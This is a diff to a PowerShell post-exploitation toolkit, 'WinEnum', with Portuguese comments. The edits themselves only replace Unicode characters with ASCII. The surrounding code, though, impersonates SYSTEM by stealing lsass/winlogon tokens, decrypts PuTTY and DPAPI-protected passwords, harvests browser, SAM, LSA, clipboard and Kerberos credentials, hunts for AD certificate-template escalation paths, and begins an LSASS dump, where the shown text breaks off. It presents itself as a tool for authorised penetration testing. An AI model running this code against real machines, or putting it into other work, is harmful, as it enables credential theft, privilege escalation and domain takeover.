@@ -36,11 +36,11 @@
 
 <#
 .SYNOPSIS
-    WinEnum v2.0 — Windows Post-Exploitation Enumeration Toolkit
+    WinEnum v2.0 -- Windows Post-Exploitation Enumeration Toolkit
 
 .DESCRIPTION
     Script PowerShell standalone para enumeracao completa de ambientes Windows
-    durante testes de penetracao autorizados. Sem dependencias externas — usa
+    durante testes de penetracao autorizados. Sem dependencias externas -- usa
     APIs nativas, WMI, ADSI e C# inline (P/Invoke).
 
     Cobre 50+ tecnicas em 15 secoes: system info, network, users, services,
@@ -60,7 +60,7 @@
     Se omitido, executa todas as secoes.
 
 .PARAMETER Quick
-    Modo rapido — pula enumeracoes demoradas (arvore de diretorios, busca em arquivos).
+    Modo rapido -- pula enumeracoes demoradas (arvore de diretorios, busca em arquivos).
 
 .PARAMETER NoDump
     Nao copia artefatos (SAM, Login Data, etc.), apenas enumera.
@@ -126,16 +126,16 @@ param(
 # --- Banner ---
 $banner = @"
 
- ╔══════════════════════════════════════════════════════════════╗
- ║          __        ___       _____                          ║
- ║          \ \      / (_)_ __ | ____|_ __  _   _ _ __ ___    ║
- ║           \ \ /\ / /| | '_ \|  _| | '_ \| | | | '_ ' _ \  ║
- ║            \ V  V / | | | | | |___| | | | |_| | | | | | |  ║
- ║             \_/\_/  |_|_| |_|_____|_| |_|\__,_|_| |_| |_|  ║
- ║                                                              ║
- ║          Windows Post-Exploitation Enumeration v2.0          ║
- ║          github.com/vinniboy021-blip/WinEnum                 ║
- ╚══════════════════════════════════════════════════════════════╝
+ +==============================================================+
+ |          __        ___       _____                            |
+ |          \ \      / (_)_ __ | ____|_ __  _   _ _ __ ___      |
+ |           \ \ /\ / /| | '_ \|  _| | '_ \| | | | '_ ' _ \   |
+ |            \ V  V / | | | | | |___| | | | |_| | | | | | |   |
+ |             \_/\_/  |_|_| |_|_____|_| |_|\__,_|_| |_| |_|   |
+ |                                                              |
+ |          Windows Post-Exploitation Enumeration v2.0          |
+ |          github.com/vinniboy021-blip/WinEnum                 |
+ +==============================================================+
 "@
 Write-Host $banner -ForegroundColor Cyan
 Write-Host " [*] Timestamp : $(Get-Date -Format 'yyyy-MM-dd HH:mm:ss')" -ForegroundColor DarkGray
@@ -271,7 +271,7 @@ namespace WinEnumNative
         // Leitores big-endian com bounds checking: SQLite armazena inteiros em network byte order
         private ushort ReadUInt16BE(int off) { if (!InBounds(off, 2)) return 0; return (ushort)((_data[off] << 8) | _data[off + 1]); }
         private uint ReadUInt32BE(int off) { if (!InBounds(off, 4)) return 0; return (uint)((_data[off] << 24) | (_data[off + 1] << 16) | (_data[off + 2] << 8) | _data[off + 3]); }
-        // Le um varint SQLite (1-9 bytes, MSB indica continuacao) — com bounds check
+        // Le um varint SQLite (1-9 bytes, MSB indica continuacao) -- com bounds check
         private long ReadVarInt(int off, out int bytesRead)
         {
             long v = 0; bytesRead = 0;
@@ -452,7 +452,7 @@ namespace WinEnumNative
 
     // Decriptador de senhas salvas em sessoes PuTTY no registro do Windows.
     // A chave AES-128 e derivada de SHA1(host + username), truncada em 16 bytes.
-    // IV zerado, CBC, sem padding — formato proprietario do PuTTY.
+    // IV zerado, CBC, sem padding -- formato proprietario do PuTTY.
     public static class PuTTY
     {
         // Recebe host, username e o hexadecimal da senha cifrada (do registro)
@@ -526,7 +526,7 @@ namespace WinEnumNative
         }
         // Tenta impersonar SYSTEM: habilita debug priv, abre handle de winlogon/lsass/services,
         // duplica o token deles como impersonation e chama ImpersonateLoggedOnUser.
-        // Retorna true se conseguiu — a partir daqui o thread roda como NT AUTHORITY\SYSTEM.
+        // Retorna true se conseguiu -- a partir daqui o thread roda como NT AUTHORITY\SYSTEM.
         public static bool ImpersonateSystem()
         {
             if (!EnableSeDebugPrivilege()) return false;
@@ -555,7 +555,7 @@ namespace WinEnumNative
             }
             return false;
         }
-        // Reverte a impersonacao — volta ao token original do processo
+        // Reverte a impersonacao -- volta ao token original do processo
         public static void Revert() { RevertToSelf(); }
     }
 
@@ -626,13 +626,13 @@ namespace WinEnumNative
 }
 '@
 
-# Compila o bloco C# em memoria. Se falhar (ex: .NET incompleto), apenas avisa — o script continua sem as funcoes nativas.
+# Compila o bloco C# em memoria. Se falhar (ex: .NET incompleto), apenas avisa -- o script continua sem as funcoes nativas.
 try { Add-Type -TypeDefinition $NativeCs -ErrorAction Stop } catch { Write-Warning "Falha ao compilar C# inline: $($_.Exception.Message)" }
 
 # ============================================================
 # Achados estruturados
 # ============================================================
-# Lista global de achados estruturados — cada achado tem timestamp, hostname, categoria, severidade, item e detalhe.
+# Lista global de achados estruturados -- cada achado tem timestamp, hostname, categoria, severidade, item e detalhe.
 # Exportada no final como JSON e CSV para consumo por ferramentas de analise/SIEM.
 $Findings = [System.Collections.Generic.List[object]]::new()
 
@@ -743,7 +743,7 @@ function Get-SecretLines {
     $rx = ($Patterns | ForEach-Object { [regex]::Escape($_) }) -join '|'  # Monta regex OR de todos os padroes
     return $content | Select-String -Pattern $rx -ErrorAction SilentlyContinue | Select-Object -First $MaxLines | ForEach-Object { $_.Line.Trim() }
 }
-# Wrapper PowerShell para a classe C# Dpapi — decripta um blob DPAPI com entropy opcional
+# Wrapper PowerShell para a classe C# Dpapi -- decripta um blob DPAPI com entropy opcional
 function Unprotect-Dpapi { param([byte[]]$Data, [byte[]]$Entropy = $null); try { return [WinEnumNative.Dpapi]::Unprotect($Data, $Entropy) } catch { return $null } }
 
 # Gera uma arvore visual de diretorios (similar ao comando 'tree' do Windows).
@@ -757,7 +757,7 @@ function Show-Tree {
     try { $items = Get-ChildItem -Path $Root -Force -ErrorAction SilentlyContinue | Where-Object { $ExcludeNames -notcontains $_.Name -and -not ($_.Attributes -band [IO.FileAttributes]::ReparsePoint) } | Sort-Object @{Expression={$_.PSIsContainer}; Descending=$true}, Name | Select-Object -First $MaxItemsPerDir } catch { return }
     $count = $items.Count; $idx = 0
     foreach ($item in $items) {
-        $idx++; $isLast = ($idx -eq $count); $connector = if ($isLast) { "└── " } else { "├── " }
+        $idx++; $isLast = ($idx -eq $count); $connector = if ($isLast) { "+-- " } else { "|-- " }
         $line = $Prefix + $connector + $item.Name
         if ($item.PSIsContainer) { $line += "\" } else {
             $size = $item.Length
@@ -766,14 +766,14 @@ function Show-Tree {
         }
         if ($Writer) { $Writer.WriteLine($line) } else { $line | Out-File $Out -Append -Encoding utf8 }
         if ($item.PSIsContainer -and $CurrentDepth -lt $MaxDepth) {
-            $newPrefix = $Prefix + $(if ($isLast) { "    " } else { "│   " })
+            $newPrefix = $Prefix + $(if ($isLast) { "    " } else { "|   " })
             Show-Tree -Root $item.FullName -MaxDepth $MaxDepth -ExcludeNames $ExcludeNames -MaxItemsPerDir $MaxItemsPerDir -Prefix $newPrefix -Writer $Writer -CurrentDepth ($CurrentDepth + 1)
         }
     }
 }
 
 # ============================================================
-# CABECALHO — coleta informacoes basicas do host para o banner inicial do relatorio
+# CABECALHO -- coleta informacoes basicas do host para o banner inicial do relatorio
 # ============================================================
 # Verifica se o script esta rodando com privilegios de Administrador (elevado)
 $isElevated = $false
@@ -808,7 +808,7 @@ Add-Finding -Category "Identidade" -Item "Hostname" -Detail "$hostname | FQDN=$f
 Add-Finding -Category "Identidade" -Item "Usuario" -Detail "$whoamiCmd | Elevado=$isElevated" -Severity Info
 
 # ============================================================
-# 0. HOSTNAME / WHOAMI — identificacao completa do host e usuario
+# 0. HOSTNAME / WHOAMI -- identificacao completa do host e usuario
 #    Coleta hostname de multiplas fontes (CMD, DNS, WMI, variaveis de ambiente)
 #    e todas as informacoes de whoami (SID, privilegios, grupos, logon ID)
 # ============================================================
@@ -851,7 +851,7 @@ Try-Sec "WHOAMI" {
 }
 
 # ============================================================
-# 1. SISTEMA — propriedades detalhadas do SO, hardware, BIOS, discos, patches
+# 1. SISTEMA -- propriedades detalhadas do SO, hardware, BIOS, discos, patches
 #    Fundamental para identificar versao do Windows (para exploits version-specific),
 #    hotfixes instalados (para verificar patches ausentes) e hardware (VM detection)
 # ============================================================
@@ -884,7 +884,7 @@ Try-Sec "PROPRIEDADES DO SISTEMA E DO SO" {
 Try-Sec "PATCHES / HOTFIXES" { Get-HotFix | Select-Object Description,HotFixID,InstalledOn,InstalledBy | Sort-Object InstalledOn -Descending | Format-Table -AutoSize | Out-File $Out -Append -Encoding utf8 }
 
 # ============================================================
-# 2. USUARIOS, GRUPOS, PRIVILEGIOS — enumeracao de contas e tokens
+# 2. USUARIOS, GRUPOS, PRIVILEGIOS -- enumeracao de contas e tokens
 #    Lista usuarios locais, membros de grupos privilegiados (Administrators, RDP Users, Backup Operators),
 #    analisa privilegios perigosos do token (SeImpersonate, SeDebug, SeBackup, etc.)
 #    e verifica membership em grupos de alto valor para lateral movement
@@ -927,7 +927,7 @@ Try-Sec "PRIVILEGIOS E GRUPOS DO USUARIO ATUAL" {
 }
 
 # ============================================================
-# 3. REDE — enumeracao completa da stack de rede
+# 3. REDE -- enumeracao completa da stack de rede
 #    Adaptadores, IPs, rotas, DNS, conexoes TCP/UDP ativas, tabela ARP,
 #    vizinhos de rede, perfis de firewall. Essencial para mapeamento de rede
 #    e identificacao de segmentos acessiveis para lateral movement.
@@ -963,7 +963,7 @@ Try-Sec "INTERFACES DE REDE" {
 }
 Try-Sec "CONEXOES ATIVAS (netstat)" { netstat -ano | Out-File $Out -Append -Encoding utf8 }
 
-# Sessoes RDP ativas e desconectadas — sessoes desconectadas podem ter tokens reutilizaveis
+# Sessoes RDP ativas e desconectadas -- sessoes desconectadas podem ter tokens reutilizaveis
 Try-Sec "SESSOES RDP" {
     "=== qwinsta (sessoes de terminal) ===" | Out-File $Out -Append -Encoding utf8
     qwinsta 2>$null | Out-File $Out -Append -Encoding utf8
@@ -975,13 +975,13 @@ Try-Sec "SESSOES RDP" {
         $disconnected = $sessions | Where-Object { $_ -match 'Disc' }
         foreach ($ds in $disconnected) {
             if ($ds -match '(\S+)\s+(\S+)\s+(\d+)\s+Disc') {
-                Add-Finding -Category "RDP Session" -Item "Sessao desconectada" -Detail "User=$($Matches[2]) SessionId=$($Matches[3]) — token potencialmente reutilizavel" -Severity Medium
+                Add-Finding -Category "RDP Session" -Item "Sessao desconectada" -Detail "User=$($Matches[2]) SessionId=$($Matches[3]) -- token potencialmente reutilizavel" -Severity Medium
             }
         }
     }
 }
 
-# Drives de rede mapeados — podem apontar para file servers com dados sensiveis
+# Drives de rede mapeados -- podem apontar para file servers com dados sensiveis
 Try-Sec "DRIVES DE REDE" {
     "=== net use ===" | Out-File $Out -Append -Encoding utf8
     net use 2>$null | Out-File $Out -Append -Encoding utf8
@@ -996,7 +996,7 @@ Try-Sec "DRIVES DE REDE" {
 }
 
 # ============================================================
-# 4. PROCESSOS E SERVICOS — inventario de processos e servicos do Windows
+# 4. PROCESSOS E SERVICOS -- inventario de processos e servicos do Windows
 #    Lista processos com PID, path, owner; servicos com path, start mode, conta de execucao.
 #    Detecta unquoted service paths (privesc classico) e binarios de servico gravaveis.
 # ============================================================
@@ -1023,7 +1023,7 @@ Try-Sec "SERVICOS POSSIVELMENTE MODIFICAVEIS (binario gravavel)" {
 }
 
 # ============================================================
-# 5. TAREFAS E PROGRAMAS — tarefas agendadas e software instalado
+# 5. TAREFAS E PROGRAMAS -- tarefas agendadas e software instalado
 #    Tarefas agendadas podem executar binarios gravaveis (privesc).
 #    Programas instalados revelam versoes vulneraveis e software de seguranca.
 # ============================================================
@@ -1033,7 +1033,7 @@ Try-Sec "PROGRAMAS INSTALADOS" {
 }
 
 # ============================================================
-# 6. CREDENCIAIS NATIVAS — coleta de credenciais salvas no Windows
+# 6. CREDENCIAIS NATIVAS -- coleta de credenciais salvas no Windows
 #    cmdkey (credential manager), vaultcmd (vault), autologon no registro,
 #    PuTTY/VNC/WinSCP no registro, DPAPI master keys, LSA secrets (requer SYSTEM)
 # ============================================================
@@ -1070,7 +1070,7 @@ Try-Sec "LSA SECRETS / CACHED DOMAIN CREDS (requer SYSTEM)" {
 }
 
 # ============================================================
-# 7. PRIVESC — vetores de escalacao de privilegios
+# 7. PRIVESC -- vetores de escalacao de privilegios
 #    PATH hijacking, AlwaysInstallElevated, UAC config, LAPS ausente
 # ============================================================
 # Verifica se algum diretorio no PATH do sistema e gravavel por usuarios nao-admin (DLL/EXE hijacking)
@@ -1080,7 +1080,7 @@ Try-Sec "UAC CONFIG" { $uac = Get-ItemProperty "HKLM:\SOFTWARE\Microsoft\Windows
 Try-Sec "LAPS" { if (-not $isElevated) { "[info] sem privilegio elevado - leitura de LAPS pode vir vazia" | Out-File $Out -Append -Encoding utf8 }; $laps = Get-ItemProperty "HKLM:\SOFTWARE\Policies\Microsoft Services\LAPS" -ErrorAction SilentlyContinue; $laps | Out-File $Out -Append -Encoding utf8; if (-not $laps) { Add-Finding -Category "Hardening" -Item "LAPS nao detectado" -Detail "Verificar manualmente" -Severity Info } }
 
 # ============================================================
-# 8. CACA A SENHAS EM ARQUIVOS — busca por credenciais em arquivos do disco
+# 8. CACA A SENHAS EM ARQUIVOS -- busca por credenciais em arquivos do disco
 #    Varre C:\Users, C:\inetpub, C:\Temp por strings sensiveis em configs, scripts, logs.
 #    Tambem verifica historico do PowerShell, senhas WiFi, GPP cpassword e arquivos vault.
 # ============================================================
@@ -1114,7 +1114,7 @@ Try-Sec "VAULTS / CONFIGS SENSIVEIS" -SkipOnQuick {
 }
 
 # ============================================================
-# 9. AD (LDAP nativo) — enumeracao de Active Directory via ADSI (sem modulo RSAT)
+# 9. AD (LDAP nativo) -- enumeracao de Active Directory via ADSI (sem modulo RSAT)
 #    Usa [adsisearcher] para consultas LDAP nativas. Detecta:
 #    - SPNs registrados (alvos para Kerberoasting)
 #    - Contas AS-REP roastable (DONT_REQ_PREAUTH)
@@ -1126,7 +1126,7 @@ if ($env:USERDNSDOMAIN) {  # So executa se a maquina estiver em um dominio AD
     Try-Sec "INFO DE DOMINIO" { net user /domain | Out-File $Out -Append -Encoding utf8; net group /domain | Out-File $Out -Append -Encoding utf8; nltest /dclist:$env:USERDNSDOMAIN | Out-File $Out -Append -Encoding utf8 }
     Try-Sec "GRUPOS DE ALTO VALOR" { foreach ($g in "Domain Admins","Enterprise Admins","Schema Admins","Backup Operators","Remote Desktop Users") { "---- $g ----" | Out-File $Out -Append -Encoding utf8; net group $g /domain | Out-File $Out -Append -Encoding utf8 } }
     Try-Sec "COMPARTIMENTOS (SMB)" { net view /all /domain | Out-File $Out -Append -Encoding utf8; Get-SmbShare | Out-File $Out -Append -Encoding utf8 }
-    # Funcao generica de busca LDAP usando [adsisearcher] — nao requer modulo ActiveDirectory (RSAT)
+    # Funcao generica de busca LDAP usando [adsisearcher] -- nao requer modulo ActiveDirectory (RSAT)
     function Search-ADNative { param([string]$Filter, [string[]]$Properties, [int]$PageSize = 500, [int]$SizeLimit = 2000); $searcher = [adsisearcher]$Filter; $searcher.PageSize = $PageSize; $searcher.SizeLimit = $SizeLimit; if ($Properties) { $searcher.PropertiesToLoad.AddRange($Properties) }; try { return $searcher.FindAll() } finally { $searcher.Dispose() } }
     # Helper para extrair uma propriedade de um resultado ADSI (retorna o primeiro valor ou $null)
     function Get-AdsiProp($result, [string]$prop) { if ($result.Properties[$prop] -and $result.Properties[$prop].Count -gt 0) { return $result.Properties[$prop][0] }; return $null }
@@ -1142,7 +1142,7 @@ if ($env:USERDNSDOMAIN) {  # So executa se a maquina estiver em um dominio AD
     }
     Try-Sec "GPOs APLICADAS" { gpresult /r | Out-File $Out -Append -Encoding utf8 }
 
-    # AD CS (Active Directory Certificate Services) — ataques ESC1-ESC8
+    # AD CS (Active Directory Certificate Services) -- ataques ESC1-ESC8
     # Enumera CAs do dominio, templates de certificado e permissoes vulneraveis
     Try-Sec "AD CS (CERTIFICATE SERVICES)" {
         "=== Enterprise CAs ===" | Out-File $Out -Append -Encoding utf8
@@ -1182,23 +1182,23 @@ if ($env:USERDNSDOMAIN) {  # So executa se a maquina estiver em um dominio AD
 
                 if ($suppliesSubject -and $hasClientAuth -and $noRA) {
                     "  [!] $tplName -> ESC1: ENROLLEE_SUPPLIES_SUBJECT + Client Auth + sem RA" | Out-File $Out -Append -Encoding utf8
-                    Add-Finding -Category "AD CS ESC1" -Item $tplName -Detail "Template permite especificar SAN (Subject Alternative Name) + Client Auth EKU + sem RA — impersonacao de qualquer usuario" -Severity Critical
+                    Add-Finding -Category "AD CS ESC1" -Item $tplName -Detail "Template permite especificar SAN (Subject Alternative Name) + Client Auth EKU + sem RA -- impersonacao de qualquer usuario" -Severity Critical
                 }
 
                 # ESC2: Any Purpose EKU (2.5.29.37.0) ou SubCA
                 if ($eku -match '2\.5\.29\.37\.0') {
                     "  [!] $tplName -> ESC2: Any Purpose EKU" | Out-File $Out -Append -Encoding utf8
-                    Add-Finding -Category "AD CS ESC2" -Item $tplName -Detail "Template com Any Purpose EKU — pode ser usado para qualquer fim" -Severity High
+                    Add-Finding -Category "AD CS ESC2" -Item $tplName -Detail "Template com Any Purpose EKU -- pode ser usado para qualquer fim" -Severity High
                 }
 
-                # ESC3: Enrollment Agent — permite requisitar certificados em nome de outros
+                # ESC3: Enrollment Agent -- permite requisitar certificados em nome de outros
                 $isEnrollmentAgent = $eku -match '1\.3\.6\.1\.4\.1\.311\.20\.2\.1'
                 if ($isEnrollmentAgent -and $noRA) {
                     "  [!] $tplName -> ESC3: Certificate Request Agent EKU" | Out-File $Out -Append -Encoding utf8
-                    Add-Finding -Category "AD CS ESC3" -Item $tplName -Detail "Enrollment Agent EKU — pode emitir certificados em nome de outros usuarios" -Severity Critical
+                    Add-Finding -Category "AD CS ESC3" -Item $tplName -Detail "Enrollment Agent EKU -- pode emitir certificados em nome de outros usuarios" -Severity Critical
                 }
 
-                # ESC4: Template ACL — verificar se grupos amplos podem editar o template
+                # ESC4: Template ACL -- verificar se grupos amplos podem editar o template
                 try {
                     $tplSD = $tpl.Properties["ntsecuritydescriptor"]
                     if ($tplSD) {
@@ -1211,11 +1211,11 @@ if ($env:USERDNSDOMAIN) {  # So executa se a maquina estiver em um dominio AD
                                     $mask = $ace.AccessMask
                                     if ($mask -band 0x00040000) {  # WriteDacl
                                         "  [!] $tplName -> ESC4: $sidStr pode modificar DACL do template" | Out-File $Out -Append -Encoding utf8
-                                        Add-Finding -Category "AD CS ESC4" -Item $tplName -Detail "$sidStr tem WriteDacl no template — pode alterar permissoes" -Severity Critical
+                                        Add-Finding -Category "AD CS ESC4" -Item $tplName -Detail "$sidStr tem WriteDacl no template -- pode alterar permissoes" -Severity Critical
                                     }
                                     if ($mask -band 0x00000002) {  # WriteProperty
                                         "  [!] $tplName -> ESC4: $sidStr pode escrever propriedades do template" | Out-File $Out -Append -Encoding utf8
-                                        Add-Finding -Category "AD CS ESC4" -Item $tplName -Detail "$sidStr tem WriteProperty — pode modificar template" -Severity High
+                                        Add-Finding -Category "AD CS ESC4" -Item $tplName -Detail "$sidStr tem WriteProperty -- pode modificar template" -Severity High
                                     }
                                 }
                             }
@@ -1226,14 +1226,14 @@ if ($env:USERDNSDOMAIN) {  # So executa se a maquina estiver em um dominio AD
                 "$tplName | NameFlag=$nameFlag | EnrollFlag=$enrollFlag | EKU=$eku | RA=$raSignature" | Out-File $Out -Append -Encoding utf8
             }
 
-            # ESC6: EDITF_ATTRIBUTESUBJECTALTNAME2 — flag na CA que permite qualquer SAN
+            # ESC6: EDITF_ATTRIBUTESUBJECTALTNAME2 -- flag na CA que permite qualquer SAN
             foreach ($ca in $cas) {
                 $caName = ($ca.Properties["cn"] | Select-Object -First 1)
                 try {
                     $caFlags = certutil -config "$caName" -getreg policy\EditFlags 2>$null
                     if ($caFlags -match 'EDITF_ATTRIBUTESUBJECTALTNAME2') {
                         "  [!] $caName -> ESC6: EDITF_ATTRIBUTESUBJECTALTNAME2 habilitado" | Out-File $Out -Append -Encoding utf8
-                        Add-Finding -Category "AD CS ESC6" -Item $caName -Detail "EDITF_ATTRIBUTESUBJECTALTNAME2 permite especificar SAN em qualquer request — impersonacao" -Severity Critical
+                        Add-Finding -Category "AD CS ESC6" -Item $caName -Detail "EDITF_ATTRIBUTESUBJECTALTNAME2 permite especificar SAN em qualquer request -- impersonacao" -Severity Critical
                     }
                 } catch { }
             }
@@ -1251,7 +1251,7 @@ if ($env:USERDNSDOMAIN) {  # So executa se a maquina estiver em um dominio AD
                         $resp = $req.GetResponse()
                         if ($resp.StatusCode -eq 200 -or $resp.StatusCode -eq 401) {
                             "  [!] $caName -> ESC8: HTTP enrollment em $httpUrl" | Out-File $Out -Append -Encoding utf8
-                            Add-Finding -Category "AD CS ESC8" -Item $caName -Detail "Enrollment HTTP sem TLS em $httpUrl — vulneravel a NTLM relay" -Severity Critical
+                            Add-Finding -Category "AD CS ESC8" -Item $caName -Detail "Enrollment HTTP sem TLS em $httpUrl -- vulneravel a NTLM relay" -Severity Critical
                         }
                         $resp.Close()
                     } catch { }
@@ -1269,7 +1269,7 @@ if ($env:USERDNSDOMAIN) {  # So executa se a maquina estiver em um dominio AD
                 $dn = ($kc.Properties["distinguishedname"] | Select-Object -First 1)
                 $kcl = ($kc.Properties["msds-keycredentiallink"] | Select-Object -First 1)
                 "  $dn -> KeyCredentialLink presente" | Out-File $Out -Append -Encoding utf8
-                Add-Finding -Category "Shadow Credentials" -Item $dn -Detail "msDS-KeyCredentialLink definido — possivel persistence ou takeover" -Severity High
+                Add-Finding -Category "Shadow Credentials" -Item $dn -Detail "msDS-KeyCredentialLink definido -- possivel persistence ou takeover" -Severity High
             }
         } catch { }
 
@@ -1282,8 +1282,8 @@ if ($env:USERDNSDOMAIN) {  # So executa se a maquina estiver em um dominio AD
                     $exportable = $false
                     try { $exportable = $c.PrivateKey.CspKeyContainerInfo.Exportable } catch { }
                     "$store :: Subject=$($c.Subject) | Thumbprint=$($c.Thumbprint) | Exportable=$exportable | NotAfter=$($c.NotAfter)" | Out-File $Out -Append -Encoding utf8
-                    if ($exportable) { Add-Finding -Category "Certificate" -Item $c.Subject -Detail "Chave privada EXPORTAVEL em $store — Thumbprint=$($c.Thumbprint)" -Severity High }
-                    else { Add-Finding -Category "Certificate" -Item $c.Subject -Detail "Chave privada presente em $store — Thumbprint=$($c.Thumbprint)" -Severity Medium }
+                    if ($exportable) { Add-Finding -Category "Certificate" -Item $c.Subject -Detail "Chave privada EXPORTAVEL em $store -- Thumbprint=$($c.Thumbprint)" -Severity High }
+                    else { Add-Finding -Category "Certificate" -Item $c.Subject -Detail "Chave privada presente em $store -- Thumbprint=$($c.Thumbprint)" -Severity Medium }
                 }
             } catch { }
         }
@@ -1291,7 +1291,7 @@ if ($env:USERDNSDOMAIN) {  # So executa se a maquina estiver em um dominio AD
 }
 
 # ============================================================
-# 10. PRIVESC ADICIONAL — vetores avancados de escalacao de privilegios
+# 10. PRIVESC ADICIONAL -- vetores avancados de escalacao de privilegios
 #    SDDL de servicos (permissoes inseguras), tarefas agendadas com binarios gravaveis,
 #    chaves Run/RunOnce com alvos gravaveis, exclusoes do Defender, WSUS sem TLS,
 #    PSModulePath gravavel, shares SMB gravaveis, IFEO debugger hijack, LSA Protection
@@ -1321,7 +1321,7 @@ Try-Sec "COM HIJACKING" {
                 $dllPath = [Environment]::ExpandEnvironmentVariables($inproc.'(default)')
                 if ($dllPath -and -not (Test-Path $dllPath -ErrorAction SilentlyContinue)) {
                     "$($clsid.PSChildName) -> $dllPath (INEXISTENTE)" | Out-File $Out -Append -Encoding utf8
-                    Add-Finding -Category "COM Hijack" -Item $clsid.PSChildName -Detail "DLL inexistente: $dllPath — pode ser substituida" -Severity High
+                    Add-Finding -Category "COM Hijack" -Item $clsid.PSChildName -Detail "DLL inexistente: $dllPath -- pode ser substituida" -Severity High
                     $comCount++
                     if ($comCount -ge 50) { "[...] limite de 50 CLSIDs atingido" | Out-File $Out -Append -Encoding utf8; break }
                 }
@@ -1369,7 +1369,7 @@ Try-Sec "WMI PERSISTENCE" {
                     default { $type }
                 }
                 "Consumer: $($c.Name) [$type] | $detail" | Out-File $Out -Append -Encoding utf8
-                Add-Finding -Category "WMI Persistence" -Item "Consumer: $($c.Name)" -Detail "$type — $detail" -Severity High
+                Add-Finding -Category "WMI Persistence" -Item "Consumer: $($c.Name)" -Detail "$type -- $detail" -Severity High
             }
         }
         if ($bindings) {
@@ -1394,13 +1394,13 @@ Try-Sec "NAMED PIPES" {
             "=== Pipes de interesse ===" | Out-File $Out -Append -Encoding utf8
             foreach ($p in $interestingPipes) {
                 $p | Out-File $Out -Append -Encoding utf8
-                Add-Finding -Category "Named Pipe" -Item ($p -replace '^\\\\.\\pipe\\', '') -Detail "Pipe exposto — potencial para impersonation ou coerced auth" -Severity Info
+                Add-Finding -Category "Named Pipe" -Item ($p -replace '^\\\\.\\pipe\\', '') -Detail "Pipe exposto -- potencial para impersonation ou coerced auth" -Severity Info
             }
         }
     } catch { "[info] Named pipes: $($_.Exception.Message)" | Out-File $Out -Append -Encoding utf8 }
 }
 
-# DLL Search Order Hijack: para processos comuns, verifica se carregam DLLs de diretórios graváveis
+# DLL Search Order Hijack: para processos comuns, verifica se carregam DLLs de diretorios gravaveis
 Try-Sec "DLL SEARCH ORDER HIJACK" {
     "=== Processos com DLLs em diretorios gravaveis ===" | Out-File $Out -Append -Encoding utf8
     try {
@@ -1414,7 +1414,7 @@ Try-Sec "DLL SEARCH ORDER HIJACK" {
                         $writable = Test-BroadWrite -Path $dir
                         if ($writable) {
                             "$($proc.Name) (PID $($proc.Id)) -> $($mod.FileName) em diretorio GRAVAVEL: $dir" | Out-File $Out -Append -Encoding utf8
-                            Add-Finding -Category "DLL Hijack" -Item "$($proc.Name):$($mod.ModuleName)" -Detail "Dir gravavel: $dir — PID $($proc.Id)" -Severity High
+                            Add-Finding -Category "DLL Hijack" -Item "$($proc.Name):$($mod.ModuleName)" -Detail "Dir gravavel: $dir -- PID $($proc.Id)" -Severity High
                         }
                     }
                 }
@@ -1424,7 +1424,7 @@ Try-Sec "DLL SEARCH ORDER HIJACK" {
 }
 
 # ============================================================
-# 11. CREDENCIAIS ADICIONAIS NATIVAS — coleta extensiva de credenciais
+# 11. CREDENCIAIS ADICIONAIS NATIVAS -- coleta extensiva de credenciais
 #    SAM/SYSTEM backups (para cracking offline), chaves SSH, credenciais cloud (AWS/Azure/GCP/K8s),
 #    .git-credentials/.netrc, browsers (Chrome/Edge/Brave/Opera/Firefox via SQLite+DPAPI),
 #    SNMP community strings, Outlook/IMAP profiles, variaveis de ambiente com segredos,
@@ -1451,7 +1451,7 @@ Try-Sec "FILEZILLA / WINSCCP / MOBAXTERM / HEIDISQL" {
 }
 Try-Sec "LOGS DE INSTALACAO COM SENHAS" -SkipOnQuick { $installDirs = @("C:\Windows\Panther","C:\Windows\Temp","$env:TEMP") | Where-Object { $_ }; $rx = 'password|senha|passwd|pwd=|secret|token|ProductKey|AdminPassword'; foreach ($id in $installDirs) { if (Test-Path $id) { $hits = Get-ChildItem $id -Recurse -File -Include *.log,*.txt,*.xml,*.inf -ErrorAction SilentlyContinue | Select-String -Pattern $rx -List -ErrorAction SilentlyContinue; if ($hits) { $hits | Select-Object Path,Line | Format-Table -AutoSize -Wrap | Out-File $Out -Append -Encoding utf8 -Width 4096; foreach ($h in $hits) { Add-Finding -Category "Install Log Secret" -Item $h.Path -Detail $h.Line.Trim() -Severity High } } } } }
 
-# Tickets Kerberos em cache local — TGS e TGT podem ser crackados offline via kerberoasting/AS-REP roasting
+# Tickets Kerberos em cache local -- TGS e TGT podem ser crackados offline via kerberoasting/AS-REP roasting
 Try-Sec "KERBEROS TICKETS" {
     "=== klist (Kerberos tickets) ===" | Out-File $Out -Append -Encoding utf8
     klist 2>$null | Out-File $Out -Append -Encoding utf8
@@ -1460,22 +1460,22 @@ Try-Sec "KERBEROS TICKETS" {
     if ($klist) {
         foreach ($tk in $klist) {
             if ($tk -match '(\S+)\s+ServicePrincipalName') {
-                Add-Finding -Category "Kerberos Ticket" -Item "TGS encontrado" -Detail "$($Matches[1]) — pode ser crackado offline" -Severity Medium
+                Add-Finding -Category "Kerberos Ticket" -Item "TGS encontrado" -Detail "$($Matches[1]) -- pode ser crackado offline" -Severity Medium
             }
         }
     }
 }
 
-# Clipboard — pode conter senhas copiadas pelo usuario
+# Clipboard -- pode conter senhas copiadas pelo usuario
 Try-Sec "CLIPBOARD" {
     "=== Conteudo do clipboard ===" | Out-File $Out -Append -Encoding utf8
     try {
         $clipText = [WinEnumNative.Clipboard]::GetText()
         if ($clipText -and $clipText.Length -gt 0) {
             if ($clipText.Length -gt 10000) {
-                "[clipboard com $($clipText.Length) caracteres — truncado a 500]" | Out-File $Out -Append -Encoding utf8
+                "[clipboard com $($clipText.Length) caracteres -- truncado a 500]" | Out-File $Out -Append -Encoding utf8
                 $clipText.Substring(0, 500) | Out-File $Out -Append -Encoding utf8
-                Add-Finding -Category "Clipboard" -Item "Conteudo sensivel detectado" -Detail "Clipboard contem dados ($($clipText.Length) chars) — pode ser sensivel" -Severity High
+                Add-Finding -Category "Clipboard" -Item "Conteudo sensivel detectado" -Detail "Clipboard contem dados ($($clipText.Length) chars) -- pode ser sensivel" -Severity High
             } else {
                 $clipText | Out-File $Out -Append -Encoding utf8
                 if ($clipText -match 'password|senha|pass|token|api_key|secret') {
@@ -1488,12 +1488,12 @@ Try-Sec "CLIPBOARD" {
     } catch { "[info] Clipboard: $($_.Exception.Message)" | Out-File $Out -Append -Encoding utf8 }
 }
 
-# LSASS Minidump — se elevado + SeDebugPrivilege, cria dump de LSASS para extraction de credentials offline
+# LSASS Minidump -- se elevado + SeDebugPrivilege, cria dump de LSASS para extraction de credentials offline
 Try-Sec "LSASS MINIDUMP" {
     if (-not $isElevated) {
